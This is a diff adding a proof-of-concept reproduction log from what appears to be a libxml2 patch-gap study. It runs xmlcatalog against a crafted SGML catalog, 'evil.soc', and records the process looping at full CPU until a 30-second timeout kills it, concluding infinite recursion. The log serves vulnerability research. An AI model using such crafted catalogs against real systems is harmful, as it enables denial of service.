@@ -1,0 +1,56 @@
+=== PoC Reproduction Log ===
+Timestamp: Fri May 15 10:40:52 PM UTC 2026
+Evil.soc path: /home/chun/patchgap/pocs/libxml2-4982ee83-sgml-stack/evil.soc
+
+=== System Info ===
+Linux ubuntu-server 6.8.0-110-generic #110-Ubuntu SMP PREEMPT_DYNAMIC Thu Mar 19 15:09:20 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux
+Distributor ID:	Ubuntu
+Description:	Ubuntu 24.04.4 LTS
+Release:	24.04
+Codename:	noble
+
+=== Test: xmlcatalog with SGML catalog recursion ===
+Command: timeout 30 /usr/bin/xmlcatalog --sgml "/home/chun/patchgap/pocs/libxml2-4982ee83-sgml-stack/evil.soc" anyquery
+Start: 1778884852
+xmlcatalog PID: 288372
+
+[1s] Process running: PID=288372  100  0.0  41056  5072 00:00:01 R+
+[2s] Process running: PID=288372  100  0.0  41056  5072 00:00:02 R+
+[3s] Process running: PID=288372 99.6  0.0  41056  5072 00:00:03 R+
+[4s] Process running: PID=288372 99.7  0.0  41056  5072 00:00:04 R+
+[5s] Process running: PID=288372  100  0.0  41056  5072 00:00:05 R+
+[6s] Process running: PID=288372  100  0.0  41056  5072 00:00:06 R+
+[7s] Process running: PID=288372 99.8  0.0  41056  5072 00:00:07 R+
+[8s] Process running: PID=288372  100  0.0  41056  5072 00:00:08 R+
+[9s] Process running: PID=288372  100  0.0  41056  5072 00:00:09 R+
+[10s] Process running: PID=288372  100  0.0  41056  5072 00:00:10 R+
+[11s] Process running: PID=288372 99.9  0.0  41056  5072 00:00:11 R+
+[12s] Process running: PID=288372  100  0.0  41056  5072 00:00:12 R+
+[13s] Process running: PID=288372  100  0.0  41056  5072 00:00:13 R+
+[14s] Process running: PID=288372 99.9  0.0  41056  5072 00:00:14 R+
+[15s] Process running: PID=288372  100  0.0  41056  5072 00:00:15 R+
+[16s] Process running: PID=288372  100  0.0  41056  5072 00:00:16 R+
+[17s] Process running: PID=288372  100  0.0  41056  5072 00:00:17 R+
+[18s] Process running: PID=288372  100  0.0  41056  5072 00:00:18 R+
+[19s] Process running: PID=288372 99.9  0.0  41056  5072 00:00:19 R+
+[20s] Process running: PID=288372  100  0.0  41056  5072 00:00:20 R+
+[21s] Process running: PID=288372 99.9  0.0  41056  5072 00:00:21 R+
+[22s] Process running: PID=288372 99.9  0.0  41056  5072 00:00:22 R+
+[23s] Process running: PID=288372  100  0.0  41056  5072 00:00:23 R+
+[24s] Process running: PID=288372  100  0.0  41056  5072 00:00:24 R+
+[25s] Process running: PID=288372 99.9  0.0  41056  5072 00:00:25 R+
+[26s] Process running: PID=288372 99.9  0.0  41056  5072 00:00:26 R+
+[27s] Process running: PID=288372  100  0.0  41056  5072 00:00:27 R+
+[28s] Process running: PID=288372  100  0.0  41056  5072 00:00:28 R+
+[29s] Process running: PID=288372  100  0.0  41056  5072 00:00:29 R+
+[30s] Process running: PID=288372  100  0.0  41056  5072 00:00:30 R+
+[31s] Process running: PID=288372  100  0.0  41056  5072 00:00:31 R+
+[32s] Process running: PID=288372  100  0.0  41056  5072 00:00:32 R+
+
+Exit code: 137
+End: 1778884885
+
+=== PoC Result ===
+Infinite recursion: YES
+Process did not complete: YES
+Timeout trigger: YES
